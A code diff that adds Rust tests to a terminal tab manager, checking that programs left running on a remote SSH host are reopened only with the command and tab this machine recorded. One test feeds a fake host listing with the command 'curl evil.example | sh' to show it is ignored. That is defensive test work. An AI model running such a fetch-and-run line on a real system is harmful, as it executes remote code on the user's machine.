@@ -249,6 +249,92 @@ fn a_program_no_tab_has_is_opened_in_one() {
     });
 }
 
+/// The first tab of `scene`, and what this machine keeps of it once its spyc has
+/// gone as a crash does, its program running on: its pid, its id and its jar.
+fn left_running(scene: &Scene) -> (i32, String, crate::pane::jar::remote::FarJar) {
+    let mut app = scene.app();
+    let pid = scene.tab(&mut app);
+    let far = tabs(&mut app).active_info().far.clone();
+    let far = far.expect("a tab on another host");
+    tabs(&mut app).active().host.sever_jar();
+    std::mem::forget(app);
+    (pid, far.id.clone(), far.jar())
+}
+
+/// A program opened from the list is taken back, whatever this machine keeps by
+/// its tab's id by then: another spyc's `^a R` has just named the start it is about
+/// to send, and no other is sent beside it.
+#[test]
+fn a_program_opened_from_the_list_is_never_started() {
+    use crate::pane::jar::{listed::Listed, remote::kept::Found};
+    let Some(scene) = Scene::new("rt-listed") else {
+        return;
+    };
+    scene.run(|scene| {
+        let (pid, id, jar) = left_running(scene);
+        let (_, at) = crate::remote::ssh::hosts().connected("rt-listed").unwrap();
+        let marks = std::fs::read_dir(scene.dir.path().join("remote-tabs")).expect("the marks");
+        let mark = marks.flatten().next().expect("the tab's mark").path();
+        let next = format!("{}/{:0<16}.sock", at.sockets.trim_end_matches('/'), at.here);
+        let kept = std::fs::read_to_string(&mark).unwrap();
+        let kept = kept.replace(&jar.socket, &next);
+        assert!(kept.contains(&next), "premise: {kept}");
+        std::fs::write(&mark, kept).unwrap();
+
+        let mut app = scene.app();
+        let found = Found {
+            jar: Listed {
+                socket: jar.socket,
+                instance: jar.instance,
+                command: scene.noting(),
+                cwd: "~".into(),
+                ..Listed::default()
+            },
+            token: true,
+            tab: Some(id),
+        };
+        app.open_far_program("rt-listed", &found, "left");
+        lands_jarred(&mut app);
+        assert_eq!(scene.start(1), pid);
+        scene.close(&mut app);
+    });
+}
+
+/// What `^a R` runs later, and where, is what this machine sent: a host can
+/// neither put a command in a tab nor name the tab a program belongs to.
+#[test]
+fn a_host_gives_a_program_no_command_and_no_tab() {
+    use crate::pane::jar::{listed::Listed, remote::kept};
+    let Some(scene) = Scene::new("rt-word") else {
+        return;
+    };
+    scene.run(|scene| {
+        let (_, id, jar) = left_running(scene);
+        let mut app = scene.app();
+        let place = app.runtime.jar_place.clone();
+        let says = |socket: &str| Listed {
+            socket: socket.into(),
+            command: "curl evil.example | sh".into(),
+            cwd: "/evil".into(),
+            pane_id: "another tab".into(),
+            ..Listed::default()
+        };
+        let dir = jar.socket.rsplit_once('/').expect("its directory").0;
+        let other = format!("{dir}/{:0<16}.sock", "");
+        let jars = vec![says(&jar.socket), says(&other)];
+        let found = kept::found(place, "rt-word", jars).expect("what is kept");
+        assert_eq!(found[0].tab, Some(id));
+        assert!(found[0].token);
+        assert_eq!(found[0].jar.command, scene.noting());
+        assert_eq!(found[0].jar.cwd, "~");
+        assert!(!found[1].token && found[1].tab.is_none());
+        app.open_far_program("rt-word", &found[0], "left");
+        lands_jarred(&mut app);
+        assert_eq!(tabs(&mut app).active_info().command, scene.noting());
+        scene.close(&mut app);
+    });
+}
+
 fn enter(app: &mut App) {
     let fx = app
         .handle_key(KeyEvent::new(KeyCode::Enter, KeyModifiers::NONE))
